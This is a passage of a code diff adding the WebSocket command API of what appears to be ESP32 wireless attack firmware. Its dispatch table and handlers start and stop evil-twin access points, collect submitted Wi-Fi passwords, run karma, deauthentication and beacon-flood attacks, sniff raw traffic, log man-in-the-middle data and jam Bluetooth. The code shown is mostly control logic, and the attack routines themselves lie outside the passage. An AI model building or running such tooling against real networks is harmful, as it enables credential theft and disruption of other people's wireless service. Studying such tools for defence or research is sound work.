+        cJSON_Delete(root);
+        api_send_status_frame(req, "error", "Missing attack_type");
+        return ESP_FAIL;
+    }
+    int type = type_item->valueint;
+    bt_jammer_start((bt_attack_type_t)type);
+    api_send_status_frame(req, "ok", "BT Attack Started");
+    cJSON_Delete(root);
+    return ESP_OK;
+}
+
+static esp_err_t api_bt_attack_stop(ws_frame_req_t *req) {
+    bt_jammer_stop();
+    api_send_status_frame(req, "ok", "BT Attack Stopped");
+    return ESP_OK;
+}
+
+static esp_err_t api_set_beacon_flood_ssids(ws_frame_req_t *req) {
+    cJSON *root = cJSON_Parse(req->payload);
+    if (root == NULL) {
+        api_send_status_frame(req, "error", "Invalid JSON");
+        return ESP_FAIL;
+    }
+    cJSON *ssids = cJSON_GetObjectItem(root, "ssids");
+    if (cJSON_IsString(ssids)) {
+        char *formatted = strdup(ssids->valuestring);
+        if (formatted) {
+            for(int i=0; formatted[i]; i++) if(formatted[i] == ',') formatted[i] = '\n';
+            deauther_set_flood_ssids(formatted);
+            free(formatted);
+        }
+    }
+    cJSON_Delete(root);
+    api_send_status_frame(req, "ok", "Flood SSIDs Updated");
+    return ESP_OK;
+}
+
+static const api_cmd_t api_cmd_list[] = {
+    { API_GET_STATUS, api_get_status },
+    { API_SET_AP_SETTINGS, api_admin_set_ap_settings },
+    { API_GET_AP_SETTINGS, api_admin_get_ap_settings },
+    { API_WIFI_SCAN, api_wifi_scan },
+    { API_START_EVILTWIN, api_start_evil_twin },
+    { API_STOP_EVILTWIN, api_stop_evil_twin },
+    { API_GET_EVILTWIN_TARGET, api_get_evlitwin_target },
+    { API_CHECK_INPUT_PASSWORD, api_check_input_password },
+    { API_GET_PASSWORDS, api_get_passwords },
+    { API_KARMA_ATTACK_SCAN, api_karma_scan },
+    { API_GET_KARMA_PROBES, api_get_karma_probes },
+    { API_KARMA_ATTACK_START, api_karma_set_target },
+    { API_DEAUTHER_START, api_deauther_start },
+    { API_DEAUTHER_STOP, api_deauther_stop },
+    { API_START_RAW_SNIFFER, api_start_raw_sniffer },
+    { API_STOP_RAW_SNIFFER, api_stop_raw_sniffer },
+    { API_GET_MITM_DATA, api_get_mitm_data },
+    { API_CLEAR_MITM_LOGS, api_clear_mitm_logs },
+    { API_SET_MITM_CONFIG, api_set_mitm_config },
+    { API_START_BEACON_FLOOD, api_start_beacon_flood },
+    { API_STOP_BEACON_FLOOD, api_stop_beacon_flood },
+    { API_SET_BEACON_FLOOD_SSIDS, api_set_beacon_flood_ssids },
+    { API_BT_SCAN, api_bt_scan },
+    { API_BT_SCAN_RESULTS, api_bt_scan_results },
+    { API_BT_ATTACK_START, api_bt_attack_start },
+    { API_BT_ATTACK_STOP, api_bt_attack_stop }
+};
+
+
+void http_api_parse(ws_frame_req_t *req)
+{
+    cJSON *root = cJSON_Parse(req->payload);
+    if (root == NULL) {
+        ESP_LOGE(TAG, "Invalid JSON received: %s", req->payload);
+        return;
+    }
+
+    cJSON *jcmd = cJSON_GetObjectItemCaseSensitive(root, "cmd");
+    if (!cJSON_IsNumber(jcmd)) {
+        ESP_LOGE(TAG, "Missing/invalid cmd");
+        cJSON_Delete(root);
+        return;
+    }
+
+    cJSON *jid = cJSON_GetObjectItemCaseSensitive(root, "req_id");
+    if (cJSON_IsNumber(jid)) {
+        req->req_id = jid->valueint; 
+    } else {
+        req->req_id = 0;
+    }
+
+    int cmd = jcmd->valueint;
+    bool handled = false;
+    for (size_t i = 0; i < sizeof(api_cmd_list) / sizeof(api_cmd_t); i++) {
+        if (api_cmd_list[i].cmd == cmd) {
+            api_cmd_list[i].handler(req);
+            handled = true;
+            break;
+        }
+    }
+
+    if (!handled) {
+        ESP_LOGW(TAG, "Unknown command: %d", cmd);
+        api_send_status_frame(req, "error", "Unknown command");
+    }
+
+    cJSON_Delete(root);
+}
+
+
+void ws_log(const char *level, const char *format, ...)
+{
+    char buffer[256];
+    va_list args;
+    va_start(args, format);
+    vsnprintf(buffer, sizeof(buffer), format, args);
+    va_end(args);
+
+    cJSON *root = cJSON_CreateObject();
+    if (root == NULL) return;
+
+    cJSON_AddStringToObject(root, "type", "log");
+    cJSON_AddStringToObject(root, "level", level);
+    cJSON_AddStringToObject(root, "msg", buffer);
+    char *payload = cJSON_PrintUnformatted(root);
+    cJSON_Delete(root);
+
+    if (payload == NULL) return;
+
+    ws_frame_req_t cmd;
+    cmd.hd = get_web_server_handle(); 
+    cmd.fd = -1; //BROADCAST
+    cmd.payload = payload;
+    cmd.len = strlen(payload);
+    cmd.need_free = true;
+
+    if (ws_send_broadcast_to_queue(&cmd) != ESP_OK) {
+        free(payload);
+    }
+}
